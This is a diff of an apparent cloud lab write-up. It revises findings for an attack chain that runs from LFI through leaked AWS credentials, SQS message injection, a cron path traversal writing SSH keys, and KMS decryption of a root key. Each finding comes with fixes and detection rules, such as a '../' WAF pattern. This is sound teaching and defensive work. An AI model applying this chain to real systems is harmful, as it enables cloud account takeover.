+**Fix:** Static allow-list of filenames. Reject `..` and `/`. Canonicalise with `realpath` and assert the resolved path is inside the application base directory.
 
-**Severity:** Critical (CVSS:3.1/AV:N/AC:L/PR:N/UI:N/S:C/C:H/I:H/A:H, 10.0)
-**Location:** `AWS_ACCESS_KEY_ID`, `AWS_SECRET_ACCESS_KEY` in the web service process environment.
-**Description:** The web app was launched with long-lived IAM user credentials in its environment.
-**Impact:** Any file read on `/proc/*/environ` yields a long-lived AWS identity.
-**Remediation:** Attach an EC2 instance profile (IAM role); use IMDSv2 for short-lived credentials. Delete the `web` IAM user.
+### F-02: AWS credentials in the web process environment
 
-### F-03: Web IAM user has `sqs:SendMessage` on the `reports` queue
+**Severity:** Critical (10.0)  
+**Location:** `AWS_ACCESS_KEY_ID`, `AWS_SECRET_ACCESS_KEY` in the web process's `/proc/self/environ`.  
+Long-lived IAM user credentials, inherited by the process, reachable via any file-read primitive.  
+**Fix:** Attach an EC2 instance profile (IAM role). Use IMDSv2 for short-lived credentials. Delete the `web` IAM user.
 
-**Severity:** High (CVSS:3.1/AV:N/AC:L/PR:L/UI:N/S:C/C:N/I:H/A:H, 7.7)
-**Location:** IAM user `web` → `sqs:SendMessage` on `arn:aws:sqs:us-east-1:<account>:reports`.
-**Description:** The web user can inject messages into a queue whose consumer trusts its input.
-**Impact:** Enables F-04.
-**Remediation:** Remove `sqs:SendMessage` from `web`. If required, restrict the queue ARN and add an SQS `Condition` on `aws:SourceArn`.
+### F-03: `web` has `sqs:SendMessage` on `reports`
+
+**Severity:** High (7.7)  
+**Location:** IAM user `web` → `sqs:SendMessage` on `arn:aws:sqs:us-east-1:461451174369:reports`.  
+The web identity can inject messages into a queue whose consumer trusts its input.  
+**Fix:** Remove `sqs:SendMessage` from `web`. If required, restrict the queue ARN and add an SQS `Condition` on `aws:SourceArn`.
 
 ### F-04: Path traversal in `/opt/report.sh`
 
-**Severity:** Critical (CVSS:3.1/AV:L/AC:L/PR:L/UI:N/S:C/C:H/I:H/A:H, 8.8)
-**Location:** `/opt/report.sh` (cron job, runs as `gregor`, every minute).
-**Description:** Reads SQS message; writes `content` to `/home/gregor/reports/<filename>` where `<filename>` is unvalidated. No canonicalisation.
-**Impact:** Arbitrary file write as `gregor`; escalates to `.ssh/authorized_keys` and SSH access.
-**Remediation:** Canonicalise with `realpath`; reject paths outside `/home/gregor/reports/`. Add `aws sqs delete-message` after processing.
+**Severity:** Critical (8.8)  
+**Location:** `/opt/report.sh` — cron job, runs as `gregor`, every minute.  
+Reads SQS messages and writes `content` to `/home/gregor/reports/<filename>` where `filename` is unvalidated.  
+**Fix:** Canonicalise with `realpath`. Reject anything outside `/home/gregor/reports/`. Add `aws sqs delete-message` after successful processing.
 
 ### F-05: `gregor` has AWS credentials in `~/.aws/credentials`
 
-**Severity:** High (CVSS:3.1/AV:L/AC:L/PR:L/UI:N/S:C/C:H/I:H/A:N, 8.0)
-**Location:** `/home/gregor/.aws/credentials`
-**Description:** Long-lived IAM user credentials stored on the OS user's home directory.
-**Impact:** Any compromise of `gregor`'s OS account is a cloud-account compromise.
-**Remediation:** Use IAM roles for EC2 workloads. OS users should never hold static AWS credentials.
+**Severity:** High (8.0)  
+**Location:** `/home/gregor/.aws/credentials`.  
+Long-lived IAM user credentials, stored on the OS user's home directory. Any compromise of the OS account is a cloud-account compromise.  
+**Fix:** Use IAM roles for EC2 workloads. OS users should never hold static AWS credentials.
 
-### F-06: `gregor` IAM user can decrypt the root-key KMS envelope
+### F-06: `gregor` can decrypt the root-key KMS envelope
 
-**Severity:** Critical (CVSS:3.1/AV:N/AC:L/PR:L/UI:N/S:C/C:H/I:H/A:H, 9.9)
-**Location:** S3 `s3://backups-<account>/access.enc` + KMS key `arn:aws:kms:us-east-1:<account>:key/<id>`.
-**Description:** `gregor` has both `s3:GetObject` on the `backups` bucket and `kms:Decrypt` on the KMS key. The object contains the root SSH private key.
-**Impact:** Full EC2 instance compromise.
-**Remediation:** KMS key policy should grant `kms:Decrypt` only to a break-glass role. Rotate the root key on any suspicion of compromise.
+**Severity:** Critical (9.9)  
+**Location:** S3 `s3://backups-461451174369/access.enc` plus KMS key `arn:aws:kms:us-east-1:461451174369:key/<KEY_ID>`.  
+`gregor` has both `s3:GetObject` on the bucket and `kms:Decrypt` on the key. The object contains the root SSH private key.  
+**Fix:** KMS key policy should grant `kms:Decrypt` only to a break-glass role. Rotate the root key on any suspicion of compromise.
 
-### F-07: No console-federation path exists from any compromised identity
+### F-07: No console-federation path from any compromised identity
 
-**Severity:** Informational (negative finding)
-**Description:** Three identity sources were evaluated for AWS Console access via `sts:GetFederationToken`:
+**Severity:** Informational (negative finding)  
+Three identity sources were checked for AWS console access via `sts:GetFederationToken`:
 
-1. **`gregor` IAM user** — `aws_consoler` returned `AccessDenied` on `sts:GetFederationToken`. Confirmed with direct `aws sts get-federation-token`.
-2. **EC2 instance profile** — IMDSv2 endpoint returned HTTP 404 on `/latest/meta-data/iam/security-credentials/`, confirming no IAM role is attached to the instance.
-3. **AWS account root user** — no permanent access keys exist on the instance (correct practice).
+1. **`gregor`** — `aws_consoler` returned `AccessDenied`. Confirmed with `aws sts get-federation-token`.
+2. **EC2 instance profile** — IMDSv2 `/latest/meta-data/iam/security-credentials/` returned HTTP 404. No role attached.
+3. **AWS account root user** — no permanent credentials on the instance (correct posture).
 
-**Impact:** Console pivot is not achievable. The credential chain terminates at CLI-level data exfiltration (`s3:GetObject`, `kms:Decrypt`), which was sufficient for full compromise.
-
-**Note on scope:** The root OS user can read the box, but the AWS account root user has no programmatic credentials on the instance. These are two different identities.
+Console pivot is not achievable. The credential chain terminates at CLI-level data exfiltration, which was sufficient for full compromise.
 
 ---
 
-## Detection
+## Detection notes
 
-**F-01 (LFI):** WAF rule: any request with `../` in a query parameter. Access-log regex: `\?.*file=.*\.\.`.
+**F-01 (LFI):** WAF rule matching `../` in any query parameter. Access-log regex `\?.*file=.*\.\.`. Trivial to detect — the LFI is not obfuscated.
 
-**F-02 (environment credential leak):** EDR scanning of `/proc/*/environ` for `AWS_` prefixed variables. Cheaper alternative: detect `sts:GetCallerIdentity` from a source outside the known-application IP range.
+**F-02 (env leak):** EDR scanning `/proc/*/environ` for `AWS_` prefixed variables. Cheaper: detect `sts:GetCallerIdentity` from a source IP outside the known application IP range.
 
-**F-03 (SQS `SendMessage`):** CloudTrail `SendMessage` events from a principal that has never sent to that queue. Baseline per queue ARN.
+**F-03 (SQS SendMessage):** CloudTrail `SendMessage` events from a principal that has never sent to that queue. Baseline per-queue senders.
 
-**F-04 (cron path traversal):** Filebeat or Falco monitoring of `/home/gregor/.ssh/authorized_keys` for content changes.
+**F-04 (cron path traversal):** Filebeat or Falco watching `/home/gregor/.ssh/authorized_keys` for content changes. Any modification to a user's SSH authorized keys outside documented rotation is high-signal.
 
-**F-05 (`.aws/credentials` on disk):** AWS GuardDuty flags IAM user credentials used from an unusual location. Enable GuardDuty in every account.
+**F-05 (creds on disk):** AWS GuardDuty has a finding type for "IAM user credentials used from an unusual location". Enable GuardDuty in every account.
 
-**F-06 (KMS `Decrypt`):** CloudTrail `Decrypt` events. Baseline principals per key ARN. Review key policies for any principal that is a *user* (not a role).
+**F-06 (KMS Decrypt):** CloudTrail `Decrypt` events. Baseline principals per key ARN. Review the key policy for any principal that is a *user* rather than a *role* — users with `kms:Decrypt` are almost always a red flag.
 
-**F-07 (no console path):** No detection needed — this is a positive finding about least-privilege design. The absence of `sts:GetFederationToken` and instance profiles is what a hardened account should look like.
+**F-07:** No detection needed. Absence of `sts:GetFederationToken` and instance profiles is what a hardened account should look like.
 
-The cloud-side detections depend on baselining, and baselining depends on knowing which principals call which APIs.
+The pattern across the cloud-side detections: **baselining**. A defender who has not baselined which principals call which APIs cannot detect any of this.
 
 ---
 
-## Tools tried but not applicable to this lab
+## Tools tried but not applicable
 
-Documented for the reader's benefit, because knowing which tool is the *wrong* tool is as important as knowing which one is right.
+Documented because a tool that does not apply is still a data point.
 
-| Tool | Why it did not apply |
+| Tool | Why not applicable |
 |---|---|
-| **Pacu `iam__privesc_scan`** | 21 escalation methods, all require IAM write permissions the `web` user does not hold. Every attempt returned `AccessDenied`. The lab path is not an IAM escalation. |
-| **pathrunner** | 81 modules, all IAM-to-IAM escalation (`iam:PassRole` + service creation, `iam:CreatePolicyVersion`, `iam:AttachUserPolicy`, `sts:AssumeRole`). No module applies to a queue-injection path. |
-| **PMapper** | `ImportError: cannot import name 'Mapping' from 'collections'` — PMapper targets Python ≤3.9; Kali ships Python 3.14. Workaround (`uv tool install --python 3.9.21`) exists but the negative IAM finding was already confirmed by Pacu. |
-| **`aws_consoler`** | `gregor` lacks `sts:GetFederationToken`; the instance has no IAM role. See F-07. |
-| **CloudFox `all-checks`** | Ran 1,058 API calls; 826 returned `AccessDenied`. A targeted `aws sqs list-queues` was sufficient. Wide enumeration is for when you have no leads; here, we had one. |
+| Pacu `iam__privesc_scan` | 21 escalation methods, all require IAM write permissions the `web` user does not have. Every attempt returned `AccessDenied`. |
+| pathrunner | 81 modules, all IAM-to-IAM escalation paths. The lab is not an IAM escalation. No module applies. |
+| PMapper | `ImportError: cannot import name 'Mapping' from 'collections'`. PMapper targets Python ≤3.9; Kali ships 3.14. Workaround via `uv --python 3.9` exists but Pacu had already confirmed the negative finding. |
+| CloudFox `all-checks` | 1,058 calls, 826 `AccessDenied`. For a scoped credential, a single `aws sqs list-queues` is the right query. |
+| aws_consoler | `gregor` lacks `sts:GetFederationToken`. Instance has no role. See F-07. |
 
----
-
-## Tools used
-
-| Tool | Purpose | Why |
-|---|---|---|
-| `nmap` | Service identification | Fast top-1000 scan |
-| Firefox | LFI testing | Manual HTTP is faster than scripting |
-| `aws-cli` | AWS API calls | Canonical, well-documented |
-| `boto3` | Custom SQS injector | Reusable, auditable, version-controlled |
-| `jq` | KMS envelope parsing | Standard JSON tool |
-| `openssh` | Key generation and login | The exploit's vehicle |
-| `script` | Terminal logging | Evidence trail |
-| Pacu | Credential ingestion and verification | `whoami` and `iam__enum_permissions` confirmed the credential and the negative IAM finding |
+Four tools, zero advances. That is not a failure of the tools — it is a signal about which tool was correct for this lab. The right tool was a 15-line boto3 script, one targeted SQS query, and one LFI read of a shell script.
 
 ---
 
 ## What I learned
 
-1. **The process environment is a credential source.** Any file read on `/proc/*/environ` is a credential-disclosure primitive. The mitigation is IAM roles, not environment variables.
+1. **The process environment is a credential source.** Any file-read primitive on a cloud-hosted process is a credential-disclosure primitive. Mitigate with IAM roles, not environment variables.
 
-2. **Read the consumer source, don't guess.** Every failed attempt on this box came from a wrong guess about the SQS message format. The correct format was one LFI read away.
+2. **Read the consumer source.** Every failed attempt on this box came from guessing the SQS message format. The correct format was one LFI read away.
 
-3. **SQS without `DeleteMessage` is a trap.** Stale messages block new ones indefinitely. Purge before each new attempt.
+3. **SQS without `DeleteMessage` is a trap.** Stale messages block new ones indefinitely. Purge before each retry.
 
-4. **Knowing which tool does not apply is a skill.** Pacu `privesc_scan`, pathrunner, and CloudFox `all-checks` all looked relevant, and none of them advanced the chain. Documenting why is more valuable than pretending they worked.
+4. **Enumerate narrow when you have a lead.** 1,058 API calls returning 826 `AccessDenied` is noise. One `aws sqs list-queues` is signal.
 
-5. **Enumerate narrow when you have a lead.** 1,058 API calls returning 826 `AccessDenied` is not reconnaissance; it is noise. One `aws sqs list-queues` was enough.
+5. **KMS is a policy surface.** Encryption at rest does not protect against a principal with `kms:Decrypt`.
 
-6. **KMS is a policy surface, not a cryptographic one.** The question is never "how does AES work"; it is "which principals can call `kms:Decrypt` on this key, and why."
+6. **Knowing which tool is wrong is a skill.** Pacu `privesc_scan`, pathrunner, PMapper, and CloudFox `all-checks` all looked relevant. None of them advanced the chain. Documenting why is more valuable than pretending they worked.
 
-7. **Least privilege is a chain property.** Each finding on its own is High. The chain — LFI → credentials → SQS → cron → lateral → KMS → root — is Critical. That is how real breaches work.
+7. **Least privilege is a chain property.** Each finding here is High on its own. The chain — LFI → credentials → SQS → cron → lateral → KMS → root — is Critical. That is how real breaches happen.
 
 ---
 
@@ -629,4 +664,3 @@ Documented for the reader's benefit, because knowing which tool is the *wrong* t
 - [PMapper](https://github.com/nccgroup/PMapper)
 - [aws_consoler](https://github.com/NetSPI/aws_consoler)
 - [pathrunner](https://github.com/DataDog/pathrunner)
-- [Kali Python packages guide](https://www.kali.org/docs/general-use/python3-external-packages/)
